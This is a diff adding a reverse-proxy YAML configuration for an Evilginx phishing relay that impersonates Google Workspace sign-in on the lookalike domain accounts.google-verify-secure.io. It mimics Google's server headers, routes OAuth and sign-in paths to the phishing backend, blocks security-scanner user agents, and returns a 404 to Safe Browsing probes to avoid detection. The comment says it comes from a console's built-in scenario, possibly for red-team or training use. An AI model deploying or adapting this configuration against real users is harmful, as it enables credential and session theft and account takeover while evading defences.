@@ -1,0 +1,73 @@
+# Evilginx · Google Workspace relay.
+# Re-expressed from the console's built-in scenario on the real kcaddy.yaml schema.
+# All hosts, domains and header values are taken from the built-in; none invented.
+helpers:
+  reverse_proxy:
+    evilginx_google_relay:
+      uri: http://127.0.0.1:8443
+      transport:
+        mode: http
+        tls_insecure_skip_verify: true
+        tls_server_name: accounts.google.com
+      header_up:
+        set:
+          - "X-Forwarded-Proto: https"
+          - "X-Forwarded-Host: accounts.google.com"
+        strip:
+          - Cookie
+      header_down:
+        set:
+          - "Server: gws"
+          - "X-Frame-Options: DENY"
+  headers:
+    google_mimic_headers:
+      set:
+        - "Server: gws"
+        - "Strict-Transport-Security: max-age=31536000; includeSubDomains; preload"
+      strip:
+        - X-Powered-By
+        - Via
+      defer: true
+  filters:
+    block_scanners_google:
+      type: blacklist
+      kind: ua
+      list:
+        - python-requests
+        - curl
+        - Go-http-client
+        - GoogleSecurityScanner
+  matchers:
+    google_lure_paths:
+      - path: /o/oauth2/*
+      - path: /_/lookup/accountlookup*
+      - path: /signin/v2/*
+    google_bot_honeypot:
+      - header:
+          X-Safebrowsing-Scan: "1"
+sites:
+  - domains:
+      - accounts.google-verify-secure.io
+    sitename: accounts_google_relay
+    group: phishlet_google
+    enable: true
+    tls: internal
+    reverse_proxy_template: evilginx_google_relay
+    headers_template: google_mimic_headers
+    filters_templates:
+      - block_scanners_google
+    matchers_templates:
+      - google_lure_paths
+    log:
+      auto: true
+    handle:
+      - mode: none
+        matcher: /o/oauth2/*
+        reverse_proxy_template: evilginx_google_relay
+      - mode: none
+        matcher: "@google_bot_honeypot"
+        matchers_templates:
+          - google_bot_honeypot
+        respond:
+          body: Not Found
+          code: 404
